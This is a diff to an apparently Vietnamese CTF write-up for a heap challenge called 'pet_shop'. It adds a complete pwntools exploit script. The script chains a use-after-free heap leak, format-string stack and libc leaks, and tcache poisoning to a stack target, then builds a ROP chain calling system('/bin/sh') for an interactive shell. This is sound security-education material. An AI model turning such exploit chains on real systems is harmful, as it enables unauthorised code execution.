@@ -571,7 +571,7 @@ p.sendlineafter(b'>',b'9')
 p.sendlineafter(b'>',b'6')  #shoot
 ```
 
-# Result
+# RESULT
 
 <img width="1822" height="521" alt="image" src="https://github.com/user-attachments/assets/430c4d2e-be76-41dc-a4a0-5e456d4e336b" />
 
@@ -676,6 +676,86 @@ Sau khi free chunk thì chương trình không xóa hay ghi đè con trỏ tới
 
 <img width="832" height="480" alt="image" src="https://github.com/user-attachments/assets/02e15ad4-757d-4492-a490-c03f289a2ec5" />
 
+# RESULT
+
+# Full script
+```py
+#!/usr/bin/env python3
+from pwn import *
+exe = ELF("./pet_shop_patched")
+libc = ELF("./libc.so.6")
+ld = ELF("./ld-2.39.so")
+
+context.binary = exe
+
+p=process(exe.path)
+
+# STACK & LIBC LEAK
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+
+p.sendlineafter(b'>',b'2')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.recvuntil(b'name: ')
+heap_leak=u64(b'\x00\x00'+p.recv(5)+b'\x00')
+heap_leak=heap_leak>>4
+log.info('heap leak: '+hex(heap_leak))
+p.sendlineafter(b'>',b'%8$p%13$p')
+p.sendlineafter(b'>',b'A')
+p.recvuntil(b'to:')
+data=p.recvline().split(b'0x')
+
+stack_leak=int(data[1],16)
+log.info('stack leak: '+hex(stack_leak))
+
+libc_leak=int(data[2],16)
+libc.address=libc_leak-0x2a1ca
+log.info('libc leak: '+hex(libc_leak))
+
+# TCACHE POISON
+p.sendlineafter(b'>',b'2')
+p.sendlineafter(b'>',b'1')
+
+pos=heap_leak+0x2f0
+target=stack_leak-0x10
+xor=target^(pos>>12)
+
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',p64(xor))
+p.sendlineafter(b'>',b'a')
+
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+ret=libc.address+0x0000000000028a92
+pop_rdi=libc.address+0x000000000010c08d
+payload=b'a'*14
+payload+=p64(ret)
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))
+payload+=p64(libc.sym['system'])
+p.sendlineafter(b'>',b'3')
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',p64(xor))
+p.sendlineafter(b'>',payload)
+
+p.sendlineafter(b'>',b'4')
+
+p.interactive()
+```
 Tại đây hàm printf lấy name làm tham số thứ nhất (format), mà ta được ghi đè lên name. Từ đó tạo ra lỗ hổng format string.
 
 # EXPLOIT
